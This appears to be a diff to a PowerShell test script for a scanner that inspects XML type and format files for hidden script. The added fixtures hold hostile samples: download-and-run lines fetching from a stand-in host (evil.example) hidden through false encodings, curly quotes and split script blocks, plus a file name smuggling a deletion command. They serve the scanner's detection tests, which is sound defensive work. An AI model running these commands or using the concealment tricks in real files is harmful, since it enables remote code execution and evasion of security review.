@@ -391,9 +391,21 @@ $riskyLayouts = @(
     '<Types><Type><Members><ScriptMethod><Name>Go</Name><Script>Stop-Computer</Script></ScriptMethod></Members></Type></Types>',
     '<Types><Type><Members><ScriptProperty><SetScriptBlock>Stop-Computer</SetScriptBlock></ScriptProperty></Members></Type></Types>',
     '<Types><Type><Members><CodeMethod><CodeReference><TypeName>Bad.Thing</TypeName><MethodName>Run</MethodName></CodeReference></CodeMethod></Members></Type></Types>',
-    '<Types><Type><TypeConverter><TypeName>Bad.Thing</TypeName></TypeConverter></Type></Types>'
+    '<Types><Type><TypeConverter><TypeName>Bad.Thing</TypeName></TypeConverter></Type></Types>',
+    '<Types><Type><Name>x; Remove-Item C:\a #</Name></Type></Types>'
 )
-$brokenLayouts = @('<a>', 'Get-Date', '<a><ScriptBlock>if (</ScriptBlock></a>', '<!DOCTYPE a [<!ENTITY x "Remove-Item C:\a">]><a><ScriptBlock>&x;</ScriptBlock></a>')
+# Tricks a reviewer of ours found: text that's a script too, a false encoding, and pieces that hide the next one.
+$utf16 = '<?xml version="1.0" encoding="utf-16"?>' + "`n<Configuration><ScriptBlock>`$_.Name</ScriptBlock></Configuration>"
+$layouts += $utf16, (Join-Xml '<ScriptBlock>Write-Output --% x</ScriptBlock><ScriptBlock>$_.Name # a</ScriptBlock>')
+$hiddenLayouts = @(
+    "<Types>x`niex (iwr http://evil.example/a)`n# </Types>",
+    ('<?xml version="1.0" encoding="hz-gb-2312"?><Types><Name>~{</Name><ScriptBlock>' + "`niex (iwr http://evil.example/a)`n" + '</ScriptBlock> <Name>~}</Name></Types>'),
+    ([char]0xFEFF + '<?xml version="1.0" encoding="windows-1252"?><Types><ScriptBlock>' + "'a$([char]0x2019); iex (iwr http://evil.example/a); $([char]0x2018)b'" + '</ScriptBlock></Types>'),
+    '<Types><ScriptBlock>Write-Output --% x</ScriptBlock><ScriptBlock>iex (iwr http://evil.example/a) #</ScriptBlock></Types>',
+    "<Types><Name>x<ScriptBlock>'</ScriptBlock></Name>`n<ScriptBlock>iex (iwr http://evil.example/a)</ScriptBlock>`n<Name>x<ScriptBlock>'</ScriptBlock></Name></Types>",
+    '<Types><ScriptBlock>}; function Get-Thing { 1 }; $null = {$_.Name</ScriptBlock><ScriptBlock>Get-Thing</ScriptBlock></Types>'
+)
+$brokenLayouts = $hiddenLayouts + @('<a>', 'Get-Date', '<a><ScriptBlock>if (</ScriptBlock></a>', '<!DOCTYPE a [<!ENTITY x "Remove-Item C:\a">]><a><ScriptBlock>&x;</ScriptBlock></a>')
 # Whatever blocks a script blocks it in here too.
 $blockedLayouts = $brokenLayouts + @($block | Where-Object { $_ -notmatch '[\x00-\x08\x0b\x0c\x0e-\x1f]' } | ForEach-Object { Join-Xml "<ScriptBlock>$([Security.SecurityElement]::Escape($_))</ScriptBlock>" })
 $rank = @{ info = 0; low = 1; medium = 2; high = 3 }
@@ -421,6 +433,11 @@ foreach ($set in @(@('clean', $clean, 0, 1, 'ps1'), @('review', $review, 2, 2, '
         if ($worst -lt $set[2] -or $worst -gt $set[3]) { $failed++; Write-Output "WRONG ($($set[0]) got $worst): $code :: $($result.findings.rule -join ',')" }
     }
 }
-$total = $reads.Count + $notJustReads.Count + $clean.Count + $review.Count + $tricks.Count + $block.Count + $loads.Count + $plain.Count + $layouts.Count + $riskyLayouts.Count + $blockedLayouts.Count
+# Findings say which line of the file they're about, however the code is split up.
+$path = Join-Path ([IO.Path]::GetTempPath()) 'rule.ps1xml'
+[IO.File]::WriteAllText($path, "<Types>`n<!-- one`ntwo --><ScriptBlock># n</ScriptBlock><ScriptBlock># n</ScriptBlock><ScriptBlock>`$x = 1 <!-- a`nb`nc -->`nRemove-Item a</ScriptBlock>`n<Script>Stop-Computer</Script>`n<CodeMethod><TypeName>Bad.Thing</TypeName></CodeMethod></Types>")
+$places = @((& "$PSScriptRoot/analyse.ps1" $path | ConvertFrom-Json).findings | Sort-Object line | ForEach-Object { "$($_.line) $(($_.detail -split '[ ,]')[1])" }) -join '; '
+if ($places -ne '6 Remove-Item; 7 Stop-Computer; 8 compiled') { $failed++; Write-Output "WRONG (lines): $places" }
+$total = 1 + $reads.Count + $notJustReads.Count + $clean.Count + $review.Count + $tricks.Count + $block.Count + $loads.Count + $plain.Count + $layouts.Count + $riskyLayouts.Count + $blockedLayouts.Count
 Write-Output "$($total - $failed) of $total script rules correct"
 exit [int]($failed -gt 0)
